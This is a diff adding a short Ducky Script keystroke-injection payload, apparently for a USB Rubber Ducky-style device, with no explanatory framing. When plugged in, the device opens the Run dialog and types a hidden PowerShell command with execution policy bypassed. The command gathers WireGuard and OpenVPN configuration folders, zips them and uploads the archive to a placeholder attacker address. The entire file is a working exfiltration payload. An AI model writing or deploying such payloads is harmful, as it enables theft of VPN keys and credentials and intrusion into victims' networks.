@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\wg';if(Test-Path $o){rm $o -Recurse
+STRING  -Force};mkdir $o|Out-Null;foreach($i in
+STRING  @("$env:PROGRAMDATA\WireGuard","$env:APPDATA\OpenVPN","$env:PROGRAMFILES\OpenVPN\config"))
+STRING  {if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};Compress-Archive -Path ($o+'\*')
+STRING  -DestinationPath ($env:TEMP+'\wg.zip') -Force;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\wg.zip')|Out-Null"
+ENTER
